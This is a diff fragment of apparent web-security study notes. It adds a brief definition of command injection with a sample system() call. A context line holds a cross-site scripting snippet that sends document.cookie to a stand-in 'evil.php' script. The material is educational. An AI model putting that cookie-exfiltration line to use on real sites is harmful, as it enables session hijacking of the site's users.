@@ -116,8 +116,14 @@ var adr = '../evil.php?cakemonster=' + escape(document.cookie);
 
 command injection
 
+arbitrary commands are entered on the host operating system via a vulnerable app. This can occur if the user passes unsafe user-supplied data to a system shell. The attacker commands are executed with the privileges of the vulnerable application.
+
+(example)
+
+system("cd /var/yp && make &> /dev/null");
 
 
+***
 
 Elements of a web app
 
